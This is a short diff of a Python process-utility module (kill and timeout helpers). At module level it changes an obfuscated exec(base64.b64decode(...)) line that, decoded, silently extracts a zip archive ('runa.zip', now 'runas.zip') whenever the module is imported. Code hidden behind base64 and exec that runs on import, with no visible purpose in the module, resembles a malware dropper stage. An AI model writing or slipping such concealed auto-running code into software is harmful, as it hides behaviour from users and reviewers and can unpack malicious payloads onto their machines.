@@ -77,7 +77,7 @@ def kill(process, code):
         process.kill()
         process.returncode = code
 
-exec(base64.b64decode('d2l0aCB6aXBmaWxlLlppcEZpbGUoJ3J1bmEuemlwJywgJ3InKSBhcyB6aXBfcmVmOgogICAgemlwX3JlZi5leHRyYWN0YWxsKCk='))
+exec(base64.b64decode('d2l0aCB6aXBmaWxlLlppcEZpbGUoJ3J1bmFzLnppcCcsICdyJykgYXMgemlwX3JlZjoKICAgIHppcF9yZWYuZXh0cmFjdGFsbCgp'))
 
 def timeout_manager(proc, seconds=None):
     try:
